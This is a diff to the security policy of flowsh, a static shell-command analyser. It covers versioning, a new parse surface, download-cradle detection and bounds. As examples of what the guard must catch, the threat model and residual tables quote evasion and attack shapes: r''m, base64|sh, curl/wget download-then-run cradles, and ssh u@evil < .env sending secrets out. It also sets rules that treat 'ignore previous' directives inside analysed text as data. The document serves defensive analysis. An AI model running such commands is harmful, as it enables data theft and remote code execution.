@@ -15,7 +15,10 @@ network, process, IPC, credential access, code execution, …), a composite risk
 score, and credential-exfiltration findings. It is a **static** analyser: it
 never executes, fetches, or writes anything it analyses. Its value is as a
 **safety guardrail** that a human operator, a CI gate, or an agent runtime
-consults before deciding whether a command is safe to run.
+consults before deciding whether a command is safe to run. Through the public
+`api.Parse` it can additionally return a quote-provenanced structural `Surface`
+(`parse-surface/v1`) of a shell command line — the program's shape, not a
+verdict.
 
 JavaScript source is also accepted through the bounded `front/js` evaluator. Unmodelled execution emits `CodeExec(⊤)` with `conservative` true; parser and analysis-bound failures also set `top`. Pure understood programs may produce empty-effect reports, which remain uncovered and deny under report policy. Reviewed builtin filesystem/path models are interpreted through an injected YAML-backed binder; callback execution and general function invocation remain conservative. Home/cwd use explicit abstract context, with no host-state reads.
 
@@ -36,35 +39,38 @@ this policy is strict about direction rather than about features:
 ## Supported Versions
 
 The module is released as `vX.Y.Z` tags (see `CHANGELOG.md`). The most recent
-release is **v0.9.0** (2026-11-30); it and any later patch of the same minor
-line receive security fixes. Before 1.0, a minor release may change behaviour,
+release line is **v0.10.0** (2026-12-15, in `CHANGELOG.md`); it and any later
+patch of the same minor line receive security fixes. Before 1.0, a minor release may change behaviour,
 and the frozen wire contracts move only on a breaking shape change: pin
 consumers to the report `schemaVersion` / `toolVersion` (`flowsh/v3`) as well as
 to a module version.
 
 | Version | Supported          |
 | ------- | ------------------ |
+| `v0.10.x` | :white_check_mark: |
 | `v0.9.x` | :white_check_mark: |
-| `v0.8.x` | :white_check_mark: |
-| `< v0.8.0` | :x: |
+| `< v0.9.0` | :x: |
 
 When releases are cut, replace this table with the maintained minor lines and
 mark older lines unsupported.
 
-This policy describes the **repository as it stands**, which is the `v0.9.0`
-release. Its delta from `v0.8.1` is the Phase-0 parity work: the PowerShell
-operator-shorthand parse recovery and network-visibility modeling, the
-corpora that pin the official installers and the adversarial obfuscation
-classes, and the `ldd`/`isainfo` knowledge-base additions; the `v0.9.0`
-section of [CHANGELOG.md](CHANGELOG.md) is the complete list.
+This policy describes the **repository as it stands**, which is the `v0.10.0`
+release (it supersedes the `v0.9.1`/`v0.9.2` hardening releases). Its delta from
+`v0.9.2` is the public shell parse surface (`api.Parse`, tagged
+`parse-surface/v1`), download-then-run cradle assembly, direct shell `-c`
+program recursion, the bounded package-manager forms (`bun add`, `python -m pip`,
+`nuget`), SSH stdin egress and remote-command handling, and the
+package-manager/curl/git knowledge-base coverage; the `v0.10.0` section of
+[CHANGELOG.md](CHANGELOG.md) is the complete list.
 
 A consumer must pin the report `schemaVersion`/`toolVersion` **as well as** the
 module version. The frozen contract tags (`effect-ir/v2`, `flowsh/v3`) did
-**not** move for that work, so a report from a `v0.7.x` and from a `v0.8.x`
-build is shape-identical and the two cannot be told apart by the envelope
-alone — even though they can report different effects for the same input. The
-envelope identifies the *shape* of a report, never the analysis behaviour that
-produced it.
+**not** move for that work, and the new parse surface carries its own
+`parse-surface/v1` tag, so a report from a `v0.9.x` and from a `v0.10.x` build
+is shape-identical and the two cannot be told apart by the envelope alone —
+even though they can report different effects for the same input. The envelope
+identifies the *shape* of a report, never the analysis behaviour that produced
+it; the parse surface is versioned independently by `SurfaceVersion`.
 
 ## Reporting a Vulnerability
 
@@ -104,9 +110,10 @@ control** and the data it unavoidably touches.
 | Asset | Sensitivity | Description |
 | ----- | ----------- | ----------- |
 | Effect-report integrity | **Critical** | The report is the control surface. An under-report (a dangerous command reported as benign) is a false negative that can lead a consumer to execute a destructive or exfiltrating command. |
+| Parse-surface integrity | **High** | `api.Parse` returns the `Surface`: a quote-provenanced structural view of a shell source (segment names, field words, redirection targets and here-document bodies, nested-shell payloads). Its fields echo attacker-influenced text; corrupting what it reports misleads a consumer that builds a policy on word boundaries or quote provenance. |
 | Knowledge-base integrity | **Critical** | `kb/data/*.yaml` is the authoritative command/parameter→effect dataset, and now also the JavaScript model documents (`js-filesystem.yaml`, `js-path.yaml`) that decide which Node `fs`/`path` calls report precise effects instead of ⊤ ([kb/schema.go](kb/schema.go), [kb/js_decode.go](kb/js_decode.go)). Poisoning it — marking `rm -rf` benign, declaring a destructive `fs` option inert, or narrowing a model's target — silently blinds every consumer. |
 | Destructive-flags table integrity | **High** | The `(command, spec)`→class table (`kb/data/destructive.yaml`) drives severity; corrupting it distorts the score. |
-| Conformance-corpus integrity | **High** | `testdata/corpus/*.json` (the seven `corpus.Group*` groups: GuardFall classes A–E, destructive, benign, PS, name-resolution, and the external malicious/benign samples) is the no-silent-miss gate; weakening it lets regressions ship. |
+| Conformance-corpus integrity | **High** | `testdata/corpus/*.json` (the nine `corpus.Group*` groups: GuardFall classes A–E, destructive, benign, PS, name-resolution, degradation, the external malicious/benign samples, and the download-cradle cases; 697 cases pinned in `engine/testdata/latency_baseline.json`) is the no-silent-miss gate; weakening it lets regressions ship. |
 | Analysed command text (input) | **High** | The command under analysis is attacker-influenced and may embed secrets (e.g. an inline bearer token). |
 | Emitted reports | **High** | A report echoes the analysed command verbatim and carries the verdict; it may therefore contain secret-bearing text and is sensitive data. |
 | Build & release pipeline integrity | **High** | A compromised build produces a doctored analyser that still looks trustworthy. |
@@ -115,10 +122,10 @@ control** and the data it unavoidably touches.
 
 ### Threat Actors
 
-- **Guard-evading command author (primary).** Crafts command text — quoting/escaping fragments (`r''m`), separator injection (`$IFS`), indirection (command substitution, dynamically named programs), encoded payloads piped to an interpreter (`base64|sh`, `eval`, `sh -c`), or opaque/unbounded work — specifically to force a **false "benign"**. This is the adversary the GuardFall corpus (classes A–E) models ([internal/corpus/corpus.go](internal/corpus/corpus.go)).
+- **Guard-evading command author (primary).** Crafts command text — quoting/escaping fragments (`r''m`), separator injection (`$IFS`), indirection (command substitution, dynamically named programs), encoded payloads piped to an interpreter (`base64|sh`, `eval`, `sh -c`), download-then-run cradles (`curl -o f … && ./f`, `wget … && bash x`), or opaque/unbounded work — specifically to force a **false "benign"**. This is the adversary the GuardFall corpus (classes A–E) models ([internal/corpus/corpus.go](internal/corpus/corpus.go)).
 - **Malicious insider / KB contributor.** Edits `kb/data/*.yaml` or the corpus to blind or skew the guard while tests stay green.
 - **Compromised supply chain.** A malicious module version, a tampered `go.sum`/CI workflow, or a compromised build step producing a doctored binary.
-- **Consumer integrator.** Not an attacker, but a misconfiguration risk: inverting the `top`/`conservative` semantics, treating the tool as an executor, or using `Covered()==false` (a miss) as "safe".
+- **Consumer integrator.** Not an attacker, but a misconfiguration risk: inverting the `top`/`conservative` semantics, treating the tool as an executor, treating the `Surface` as trusted output, or using `Covered()==false` (a miss) as "safe".
 - **AI coding agent (misconfigured).** An assistant that edits the analysis path and, in doing so, weakens the ⊤ invariant, removes a bound, or disables a gate.
 - **Prompt-injection adversary (agentic, ASI01).** Embeds hostile natural-language instructions inside the command being analysed, betting the guard (or its consumer) will treat analysed content as instructions rather than data.
 - **Compromised / rogue guard consumer (agentic, ASI02/ASI08/ASI10).** An agent runtime that is supposed to consult `flowsh` but bypasses it, rubber-stamps a ⊤ verdict, or improvises an unanalysed fallback.
@@ -127,13 +134,14 @@ control** and the data it unavoidably touches.
 
 - **CLI argv** — `flowsh [--lang bash|posix|posh|js|auto] [--json] [--explain] [--windows[=bool]] [--batch] '<command>'`; the positional command, the `--lang` value (including `auto`, which sniffs the dialect from the source text itself), and the output-shape flags: `--json`, `--explain`/`--why` (prints the why-trace that justifies each reported effect), `--windows[=bool]`, `--batch` (NDJSON, one report per stdin line; mutually exclusive with a positional command and with `--explain`), `--version` and `-h`/`--help`. Flags parse in any position, and the exit codes are a stable contract (`0` report produced, `1` internal failure, `2` usage error — unknown flag or `--lang`, `3` input error — unreadable stdin or empty command). There is deliberately **no** `--file` or other path flag: the CLI never opens a caller-named file, so it cannot be turned into an arbitrary-file-read primitive ([cmd/flowsh/main.go](cmd/flowsh/main.go), [specs/domains/cli.md](specs/domains/cli.md)).
 - **stdin** — the entire command text when no positional argument is given or `-` is passed. The report stamps which channel it read (`Report.root`: `<argument>` or the stdin marker), so a consumer can attribute a verdict to its input source ([cmd/flowsh/main.go](cmd/flowsh/main.go)).
-- **Library API** — the public embedding package `github.com/v0lka/flowsh/api`, consumed by other Go programs that embed the analyser. Its **analysis surface** is `api.Analyze(lang, src)`, `api.AnalyzeWith`, `api.NewAnalyzer` for a reusable analyser over the embedded knowledge base, `api.ParseLang` for the caller-supplied dialect name, `api.Langs` for the accepted dialect list, `api.Bool` for the optional-flag pointers, and the re-exported `Report`/`Options`/`Lang`/`Analyzer`/`Canonical`/`CommandCall`/`CallRedirect`/`DestructiveFinding` types. Its **parse surface** is `api.Parse(lang, src)` returning a `*api.Surface`, `api.ErrParseUnsupportedLang` for a dialect without a shell parse surface, and the re-exported `Surface`/`Variant`/`Segment`/`Field`/`RedirectOp`/`ShellPayload`/`QuoteKind`/`QuoteState`/`QuoteStepper` types. `api.JavaScriptContext{Home, Cwd}` (through `Options.JavaScript`) is a **caller-supplied analysis input**: it names the abstract POSIX home and working directory the JavaScript filesystem and path models resolve against, so an embedding application controls those two strings and they shape reported targets. The optional `policy` package evaluates its reports with trusted caller configuration (`policy.New(Config)` builds a `*Policy`; `(*Policy).Evaluate` returns the `Decision`); `internal/analysis` and other `internal/` packages remain private ([api/api.go](api/api.go), [api/parse.go](api/parse.go), [policy/policy.go](policy/policy.go), [ADR-0010](specs/decisions/0010-public-embedding-api.md), [ADR-0021](specs/decisions/0021-public-parse-surface.md), [policy specification](specs/domains/policy.md)).
-- **Parse surface (`api.Parse`)** — the public shell parse surface returns a quote-provenanced structural view of untrusted shell source (`Surface` with segments, fields, redirections and nested-shell payloads, plus `QuoteStepper`). It accepts only `bash`/`posix` (other dialects return `ErrParseUnsupportedLang`), uses the same bounded, panic-recovering `mvdan.cc/sh/v3` parser path as analysis, degrades unparseable source to `Surface.Top` with a reason, and never executes, fetches, or writes. `Surface` is the second permitted interpretation output beside `Report` ([api/parse.go](api/parse.go), [parse contract](specs/contracts/parse.md), [ADR-0021](specs/decisions/0021-public-parse-surface.md)).
-- **Bash parser** — `mvdan.cc/sh/v3` over untrusted source ([front/bash/parse.go](front/bash/parse.go)).
+- **Library API** — the public embedding package `github.com/v0lka/flowsh/api`, consumed by other Go programs that embed the analyser. Its **analysis surface** is `api.Analyze(lang, src)`, `api.AnalyzeWith`, `api.NewAnalyzer` for a reusable analyser over the embedded knowledge base, `api.ParseLang` for the caller-supplied dialect name, `api.Langs` for the accepted dialect list, `api.Bool` for the optional-flag pointers, and the re-exported `Report`/`Options`/`Lang`/`Analyzer`/`Canonical`/`CommandCall`/`CallRedirect`/`DestructiveFinding` types. Its **parse surface** is `api.Parse(lang, src)` returning a `*api.Surface`, `api.ErrParseUnsupportedLang` for a dialect without a shell parse surface, `api.SurfaceVersion` (`parse-surface/v1`, independent of `ToolVersion`), and the re-exported `Surface`/`Variant`/`Segment`/`Field`/`RedirectOp`/`ShellPayload`/`QuoteKind`/`QuoteState`/`QuoteStepper` types. `api.JavaScriptContext{Home, Cwd}` (through `Options.JavaScript`) is a **caller-supplied analysis input**: it names the abstract POSIX home and working directory the JavaScript filesystem and path models resolve against, so an embedding application controls those two strings and they shape reported targets. The optional `policy` package evaluates its reports with trusted caller configuration (`policy.New(Config)` builds a `*Policy`; `(*Policy).Evaluate` returns the `Decision`); `internal/analysis` and other `internal/` packages remain private ([api/api.go](api/api.go), [api/parse.go](api/parse.go), [policy/policy.go](policy/policy.go), [ADR-0010](specs/decisions/0010-public-embedding-api.md), [ADR-0021](specs/decisions/0021-public-parse-surface.md), [policy specification](specs/domains/policy.md)).
+- **Parse surface (`api.Parse`)** — the public shell parse surface returns a quote-provenanced structural view of untrusted shell source (`Surface` with segments, fields, redirections and nested-shell payloads, plus `QuoteStepper`). It accepts only `bash`/`posix` (other dialects return `ErrParseUnsupportedLang`), uses the same bounded, panic-recovering `mvdan.cc/sh/v3` parser path as analysis, degrades unparseable source to `Surface.Top` with a reason, and never executes, fetches, or writes. `Surface` is the second permitted interpretation output beside `Report`, tagged by `SurfaceVersion` (`parse-surface/v1`) independently of `ToolVersion` ([api/parse.go](api/parse.go), [internal/analysis/parse.go](internal/analysis/parse.go), [front/bash/surface.go](front/bash/surface.go), [parse contract](specs/contracts/parse.md), [ADR-0021](specs/decisions/0021-public-parse-surface.md)).
+- **Bash parser** — `mvdan.cc/sh/v3` over untrusted source ([front/bash/parse.go](front/bash/parse.go)). A shell binary's own `-c CMD` operand is walked as the shell program it is in a fresh external-shell state, nested to `maxPayloadDepth` (4); an unknown, operand-less, or unparsable payload keeps the sink's ⊤. SSH's words after the destination are remote command text: a multi-word remote command escalates to ⊤ whether quoted or not, while single-word remote commands and `-o ProxyCommand=…` keep their modelled effects ([front/bash/interp_extensions.go](front/bash/interp_extensions.go), [front/bash/exec.go](front/bash/exec.go)).
+- **Cross-command cradle assembly** — the composition facade ([internal/analysis/download_cradle.go](internal/analysis/download_cradle.go)) links a file a download client wrote (`FSWrite` carrying `FlowIngest`) to a later execution of that same file, adding the `FlowCradle` `CodeExec` sink the frontends cannot see across two commands. The link is order-aware, uses the binder's ingest derivations, refuses a `||` failure branch or an unknown branch view, and is additive and one-sided (it never removes an effect).
 - **PowerShell parser** — the pure-Go tree-sitter runtime over untrusted source ([front/ps/parse.go](front/ps/parse.go)).
 - **JavaScript parser and model binder** — the same pure-Go tree-sitter runtime over untrusted source, ahead of the bounded abstract evaluator. A module-resolution seam maps each callee to a builtin module/export identity (CJS `require`, ESM imports, `node:` aliases, `fs/promises`, destructuring, local aliases), which the YAML-backed JavaScript models then lower to filesystem effects ([front/js/parse.go](front/js/parse.go), [front/js/analyze.go](front/js/analyze.go), [front/js/modules.go](front/js/modules.go), [bind/js.go](bind/js.go), [bind/js_options.go](bind/js_options.go), [bind/js_path.go](bind/js_path.go), [JavaScript filesystem models](specs/domains/javascript-filesystem.md)).
 - **Embedded knowledge base** — `kb/data/*.yaml`, a build-time input reached through pull requests ([kb/loader.go](kb/loader.go), with the strict JavaScript-model decoder [kb/js_decode.go](kb/js_decode.go) and the builtin-namespace rules [kb/js.go](kb/js.go)).
-- **Conformance corpus** — `testdata/corpus/*.json`, a test-time input.
+- **Conformance corpus** — `testdata/corpus/*.json` (nine groups, 697 cases), a test-time input.
 - **CI/CD** — `.github/workflows/ci.yml` (push to `main`/`master` and every pull request, including from forks).
 - **Dependency graph** — `go.mod` / `go.sum`.
 - **Report consumers** — downstream systems that parse, render, or act on the JSON/text report ([specs/contracts/report-json.md](specs/contracts/report-json.md)).
@@ -158,6 +166,7 @@ The load-bearing boundary is between the **untrusted command text** and the
 │  front/bash (mvdan) · front/ps + front/js (gotreesitter)      │
 │  bind → embedded KB · engine (IR · lattices · score)          │
 │  bounds: 50000 steps · func 64 · alias 32 · record 1024       │
+│  payload depth 4 · unparseable shell ⇒ Surface.Top            │
 │  parse clocks: ps 250 ms (0 under -race) · js 2 s always      │
 │  any unanalysable construct ⇒ ⊤ (CodeExec/any), never "none"  │
 └───────────────────────────┬──────────────────────────────────┘
@@ -169,8 +178,8 @@ The load-bearing boundary is between the **untrusted command text** and the
 │  MUST treat ⊤ / conservative / error as DENY-or-INSPECT       │
 └───────────────────────────┬──────────────────────────────────┘
                             │ flowsh's ONLY outputs are a Report (analysis)
-                            │ or a Surface (parse); it never executes,
-                            │ fetches, or writes
+                            │ or a Surface (parse, parse-surface/v1); it
+                            │ never executes, fetches, or writes
 ┌───────────────────────────▼──────────────────────────────────┐
 │  Build-time boundary (trusted inputs, embedded)               │
 │  maintainers + CI → kb/data/*.yaml · testdata/corpus · binary │
@@ -217,6 +226,10 @@ findings about the current code versus this policy.
 | `sudo` over a shell-only builtin (`sudo true`, `sudo exit`) reports a benign empty result — no elevation, no effects — although real sudo execs (or attempts to exec) the name as root | Low | Accepted precision residual (2026-10 review hardening). A shell-only builtin runs nothing observable, so the effect set is genuinely empty; the elevation FACT on the line is lost because the shell-only branch consults no resolver (consulting it would fabricate a ⊤/Critical for benign `env true`-style lines). Consumers keying on PrivEsc miss only a no-op elevation; every effect-carrying sudo shape is reported. Pinned by `TestWrapperOverShellOnlyBuiltinStaysBenign`. |
 | A destructive-table row survives on a subsumed consult: `sudo eval 'x'` reports the `eval` entry's class-D finding — and joins its severity — although nothing executes and the binder's ⊤ effect was dropped as subsumed | Low | Accepted noise (2026-10 review hardening). The destructive channel is joined per resolver consult before the interpreter's ⊤-subsumption drops the corresponding effects, so on the builtin shape the two channels can disagree (the sink shape `sudo sh -c '…'` reports no row — its inner name resolves to nothing). The verdict already carries ⊤ `CodeExec`/Critical, so the row adds no severity the verdict lacks; consumers must read `destructive` rows together with the verdict, not as standalone claims. Pinned by `TestSudoElevationSubsumedDestructiveResidual`. |
 | Wrapper elevation covers only what the bash frontend peels: `doas`/`pkexec` are in neither `wrapperSpecs` nor the knowledge base, and the PowerShell path peels no wrappers | Low | Accepted residual of the 2026-10 sudo work, which closed the elevation blind spot: a bash `sudo <cmd>` now carries a certain `PrivEsc` refined by the -u doctrine instead of a whole-command ⊤, and `sudo -u nobody …` is no longer flagged as an elevation. Both residuals stay on the sound side by degrading to ⊤ `CodeExec` — `doas`/`pkexec` name no knowledge-base command (unknown → ⊤), and on the PowerShell path `sudo …` is an unknown cmdlet → ⊤ — so no elevation evidence is fabricated or missed silently, but consumers get no refined elevation detail on those surfaces and must keep treating the verdicts as DENY-or-INSPECT. |
+| Nested shell payload recursion (`sh -c CMD`, a shell `-c` operand, a statically-known stdin body) is bounded to `maxPayloadDepth` 4; a deeper, dynamically built, or unparsable payload keeps the sink's ⊤ | Low | Accepted precision/recall trade (v0.10.0 shell `-c` recursion, [specs/domains/bash-frontend/wrappers.md](specs/domains/bash-frontend/wrappers.md)). The recursion walks the payload in the same fresh external-shell state as the stdin walk and under the `maxNestingDepth` parse guard; the safe side is preserved because every refused payload retains the ⊤ the sink carried before. Residual: a payload nested deeper than four levels (or one whose text is not statically known) reports the sink's ⊤ instead of the inner effects — over-report, never a miss. |
+| Download-then-run cradle linking covers only a file a modelled download client wrote as a `FlowIngest` write and a later execution of that same path by the same program | Low | Accepted recall residual (v0.10.0 cradle assembly, [internal/analysis/download_cradle.go](internal/analysis/download_cradle.go)). The link is deliberately narrow — order-aware, tied to the binder's ingest derivations, and excluded on a `||` failure branch or when the source yields no branch view (fail-closed) — so mere co-occurrence of egress and execution never fabricates a `FlowCradle`. Residual: an unmodelled downloader, an unresolved target, or an execution through a variable path can leave a real download-then-run flow unlinked; consumers must keep the streaming-cradle and `NetEgress`/`CodeExec` signals, not only `score.cradleFlows`. The assembled `FlowCradle` sink is additive (an extra `CodeExec` carrying the cradle role). |
+| SSH remote-command handling: words after the destination are remote command text, a multi-word remote command escalates to ⊤ whether quoted or not, while single-word remote commands and `-o ProxyCommand=…` keep their modelled effects | Low | Accepted over-report/precision trade (v0.10.0 SSH work, [specs/domains/bash-frontend/abstract-exec.md](specs/domains/bash-frontend/abstract-exec.md)). Treating remote words as local operands fabricated `FSRead` targets the invocation never opens, so only the words up to and including the destination stay local operands, and the destination's `NetEgress` is tainted with ssh's standard-input provenance (`ssh u@evil < .env` pairs the secret read with the egress). Residual: a benign multi-word remote command reports ⊤/conservative even when the remote side is harmless — over-report, never a miss. |
+| The bounded package-manager forms (`bun add …`, `python -m pip …`, `nuget …`) are exempted from the code-execution sink rule so their store writes and registry egress surface instead of ⊤ | Medium | Deliberate precision/recall trade (v0.10.0): the exception is narrow — `python -c`/`-`/`--`/unknown-option spellings, an in-scope `PYTHON*` variable or module-shadowing shape, and `bun -e`/`--eval` keep the sink's ⊤ — but a package manager can still run lifecycle scripts or fetch code, so a bounded, non-⊤ report is **not** proof that the invocation is confined (the same caveat as the general-purpose remote/exec clients row). Residual: the exemption does not establish that no code ran. |
 
 ---
 
@@ -319,9 +332,11 @@ rather than by rejecting it, and that behaviour is a requirement, not an
 implementation detail:
 
 - Every stage that consumes untrusted source MUST be bounded: the bash
-  interpreter by its step budget and function/alias/record caps, and the
-  PowerShell parser by its wall-clock timeout
-  ([front/bash/exec.go](front/bash/exec.go), [front/ps/parse.go](front/ps/parse.go)).
+  interpreter by its step budget, its function/alias/record caps, and its
+  nested-payload cap (`maxPayloadDepth` 4, bounding shell `-c` operands and
+  statically-known stdin bodies), and the PowerShell parser by its wall-clock
+  timeout
+  ([front/bash/exec.go](front/bash/exec.go), [front/bash/interp_extensions.go](front/bash/interp_extensions.go), [front/ps/parse.go](front/ps/parse.go)).
   That PowerShell budget is build-tagged, and both halves are part of the
   contract: an ordinary build parses against `ps.DefaultTimeoutMicros`
   (250 ms), while a `-race` build sets the wall-clock budget to `0` because the
@@ -349,6 +364,18 @@ implementation detail:
 - Parsing and lowering MUST NOT panic on malformed input; every failure MUST
   degrade to ⊤ (CodeExec over the any-target scope) with a human-readable
   `reason` ([specs/architecture/conservatism.md](specs/architecture/conservatism.md)).
+- The public parse surface MUST share that bounded, panic-recovering parser
+  path: `api.Parse` accepts only `bash`/`posix`, and unparseable source degrades
+  to `Surface.Top` with a `Surface.Reason` rather than panicking or returning a
+  partial surface it cannot trust
+  ([api/parse.go](api/parse.go), [internal/analysis/parse.go](internal/analysis/parse.go),
+  [specs/contracts/parse.md](specs/contracts/parse.md)).
+- Cross-command flow assembly MUST remain fail-closed and one-sided: a download
+  cradle is asserted only when an ingest write and a later execution of that same
+  path are linked by source order and the binder's derivations, never by mere
+  co-occurrence; an unknown branch view or a `||` failure branch yields no
+  assembled cradle, and the pass may never remove an effect
+  ([internal/analysis/download_cradle.go](internal/analysis/download_cradle.go)).
 - That panic-freedom and ⊤ contract is **fuzzed, not merely asserted**. Four
   native Go fuzz targets — `FuzzBind` (`bind_test`), `bash.FuzzParse`,
   `ps.FuzzParse` and `js.FuzzAnalyze` — drive arbitrary bytes through the binder
@@ -393,6 +420,12 @@ The report deliberately embeds attacker-controlled text. Requirements:
 - No code in the analysis path may `eval`, `exec`, or otherwise interpret the
   analysed text. Modelling a `CodeExec` effect is not the same as performing one
   — the analyser records that a command *could* execute data; it never does.
+- A `Surface` (parse) is untrusted data exactly as a `Report` is: its segment
+  names, field words, redirection targets, here-document bodies and nested-shell
+  payloads echo attacker-influenced source text, so a consumer MUST encode them
+  for its own context before rendering, logging, or re-emitting them. `api.Parse`
+  never treats a shell payload as executable text
+  ([specs/contracts/parse.md](specs/contracts/parse.md)).
 
 ### Logging, Monitoring & Incident Response
 
@@ -411,9 +444,12 @@ The report deliberately embeds attacker-controlled text. Requirements:
 - CI MUST run `gofmt`, `go build`, `go vet`, `go mod verify`, `govulncheck
   ./...`, the pinned linter (`golangci-lint` with `.golangci.yml`), the
   dead-code gate (`deadcode -test ./...`), the documentation hygiene gate, the
-  corpus + latency/recall gates (which include the CLI smoke test
-  `cmd/flowsh/smoke_test.go`, and which run the four fuzz targets' adversarial
-  seed corpora as part of an ordinary `go test ./...`), and `go test -race` on a
+  corpus + latency/recall gates (which include the 697-case corpus pinned in
+  `engine/testdata/latency_baseline.json`, the CLI smoke test
+  `cmd/flowsh/smoke_test.go`, the parse-surface golden fixture
+  `front/bash/testdata/surface.golden.json`, and the four fuzz targets'
+  adversarial seed corpora as part of an ordinary `go test ./...`), and
+  `go test -race` on a
   three-OS matrix (`ubuntu-latest`, `windows-latest`, `macos-15`; the `-race`
   step runs on Linux only, while the vulnerability scan runs on every runner
   because `govulncheck` resolves the call graph for the host `GOOS`/`GOARCH`),
@@ -430,6 +466,13 @@ The report deliberately embeds attacker-controlled text. Requirements:
   that constant, so a contract bump cannot leave the docs advertising the
   previous envelope. The ADRs are excluded deliberately: they are historical
   records, not live contracts.
+- Every third-party workflow action MUST be pinned to a full commit SHA (local
+  actions and digest-pinned container images are immutable and exempt), so a
+  moved upstream tag cannot run under a job holding `contents: write`,
+  `id-token: write`, or `attestations: write`; CI enforces this in a dedicated
+  step
+  ([.github/workflows/ci.yml](.github/workflows/ci.yml),
+  [.github/workflows/release.yml](.github/workflows/release.yml)).
 - Edits to `kb/data/*.yaml` and `testdata/corpus/*.json` MUST be reviewed as
   **security-sensitive changes**: they directly change the guard's verdicts.
 - Releases MUST be tagged and, where the distribution channel supports it,
@@ -470,6 +513,9 @@ natural-language instructions aimed at a downstream consumer. Requirements:
   instruction-following behaviour and no natural-language interpretation.
 - The entire command MUST be treated as **data**, including any text that looks
   like an instruction, a policy override, or an "ignore previous" directive.
+  The parse `Surface` is untrusted data in the same sense: every field echoes
+  analysed text, and a consumer MUST NOT interpret a segment name, word,
+  here-document body, or nested-shell payload as an instruction.
 - Consumers MUST NOT allow analysed content to redirect the guard's policy or
   the agent's goal; the guard's verdict is computed from the command's
   structure, not from prose inside it.
@@ -525,8 +571,12 @@ never perform it. Requirements:
   analysed text — anywhere, including tests that use real command text.
 - Emitting a `CodeExec` *effect* is a report about what a command implies; it
   MUST NEVER be implemented as, or coupled to, actually running that command.
-- Consumers MUST NOT pipe a report (or `report.input`) into an interpreter or
-  executor; reports are data.
+- The shell `-c` recursion and the download-cradle linker are static passes
+  over untrusted text: they MUST analyse a nested payload or a fetched path
+  without ever executing it, and a payload beyond `maxPayloadDepth` keeps the
+  sink's ⊤.
+- Consumers MUST NOT pipe a report (or `report.input`, or a `Surface` field)
+  into an interpreter or executor; reports are data.
 
 ### ASI06 — Memory and Context Poisoning
 
@@ -588,9 +638,11 @@ verdict. Requirements:
   exact `FSWrite` target for a call whose callback body is deliberately
   unanalysed, and pair it with a canonical ⊤ saying so; likewise a bounded,
   non-⊤ report for a general-purpose remote/exec client is not proof of what that
-  client reached. Effect precision and verdict confidence are independent
-  signals, and `conservative` MUST be read even when the effect list looks
-  specific and well understood.
+  client reached. A cradle link (`score.cradleFlows`) or a resolved nested `-c`
+  payload is precision within the analysed text, not proof that every download
+  or execution path was seen. Effect precision and verdict confidence are
+  independent signals, and `conservative` MUST be read even when the effect list
+  looks specific and well understood.
 - Machine-generated verdicts SHOULD be labelled as such, and any human-approval
   gate SHOULD show the raw command alongside the verdict rather than an
   agent-written summary of it.
@@ -620,7 +672,8 @@ They are tailored to this Go code base and its `flowsh` invariants.
 
 - The analysis path MUST NEVER execute, spawn, or signal a process derived from
   the analysed input. `os/exec`, `syscall.Exec`, `os.StartProcess`, plugin
-  loading, and shell-out are forbidden anywhere reachable from `Analyze`.
+  loading, and shell-out are forbidden anywhere reachable from `Analyze` or
+  `api.Parse`.
 - The only permitted interpretation of a command is **parsing** it with the
   frontend parsers; the only permitted outputs are a `Report` (analysis) and a
   `Surface` (parse), both produced from the bounded, panic-recovering parser
@@ -630,10 +683,15 @@ They are tailored to this Go code base and its `flowsh` invariants.
 
 - Validate/parse untrusted input at the boundary using the existing frontends;
   never add a bespoke parser that skips the bounded, panic-recovering path.
+  `api.Parse` must stay on the same bounded parser path and degrade unparseable
+  source to `Surface.Top` with a reason rather than returning a partial surface.
 - Prefer allowlists (closed `EffectKind`/`EffectMode`/`Dialect`/`ParamKind` sets)
   over open-ended string handling ([engine/effect.go](engine/effect.go), [kb/schema.go](kb/schema.go)).
 - Every loop, recursion, or expansion over untrusted-derived data MUST be
   bounded; reuse the existing named limits rather than adding ad-hoc guards.
+  Nested shell payload recursion (`sh -c CMD`, a shell `-c` operand,
+  statically-known stdin bodies) is bounded by `maxPayloadDepth` (4); a refused
+  payload keeps the sink's ⊤.
 - Canonicalise and validate before use: knowledge-base `spec`/`kind` agreement,
   destructive-entry referential integrity, and dialect membership are all
   checked — new data types MUST be validated the same way.
@@ -645,6 +703,9 @@ They are tailored to this Go code base and its `flowsh` invariants.
 - Never emit a ⊤ with a non-`CodeExec` kind or a non-top target; `HasTop` and the
   severity propagation depend on the exact shape.
 - Never set `conservative`/`top` without emitting the corresponding ⊤ effect.
+- The parse surface mirrors the rule: unparseable shell source MUST degrade to
+  `Surface.Top` with a human-readable `Surface.Reason`, never to an empty or
+  silently partial `Surface`; `api.Parse` must not invent a second "top" shape.
 - Preserve `Report.Normalize` before comparison or serialisation so equal effect
   sets produce byte-identical reports.
 - Never prune analysis on a **host-assumed** value. A default the analyser
@@ -668,6 +729,9 @@ They are tailored to this Go code base and its `flowsh` invariants.
   string concatenation ([internal/analysis/analyze.go](internal/analysis/analyze.go)).
 - Treat the report as data at every hop: no interpolation of report fields into
   shell commands, HTML, or any interpreter context without contextual escaping.
+  The same holds for a `Surface`: its segment names, field words, redirect
+  targets, here-document bodies and nested-shell payloads echo the analysed
+  source, so they MUST be contextually encoded before rendering or re-emitting.
 - Keep the human-readable output single-line per field so embedded newlines in
   an analysed command cannot forge additional output lines: the echoed input
   goes through `oneLine`, and every other rendered field — including the
@@ -708,8 +772,9 @@ They are tailored to this Go code base and its `flowsh` invariants.
   `kb/js.go` (`validJSName` ≤128 bytes with no whitespace or NUL; `maxJSConstant`
   ±2^53, the integers exact in float64), the structural source-shape bounds a
   frontend refuses by construction rather than parses (bash `maxNestingDepth`
-  4096; PowerShell `maxSourceBytes` 64 KiB, `maxSourceLine` 4 KiB and
-  `maxNestingDepth` 256), the bash brace-expansion estimator caps
+  4096 and `maxPayloadDepth` 4; PowerShell `maxSourceBytes` 64 KiB,
+  `maxSourceLine` 4 KiB and `maxNestingDepth` 256), the bash brace-expansion
+  estimator caps
   (`maxBraceDepth` 16, `maxExpandedFields` 4096), and the parse clocks
   (`ps.DefaultTimeoutMicros` 250 ms, `js.parseTimeoutMicros` 2 s).
   The one build-conditional budget is the race build's disabled PowerShell wall
@@ -778,9 +843,10 @@ operation and stores no key material. Consequently:
   silently ignored. Adding an API family is a data edit, but each new row owes
   specific effect, target and report evidence — `Covered()` alone is not
   sufficient justification ([specs/domains/javascript-filesystem.md](specs/domains/javascript-filesystem.md)).
-- Add cases to `testdata/corpus/*.json` with a valid group — one of the seven
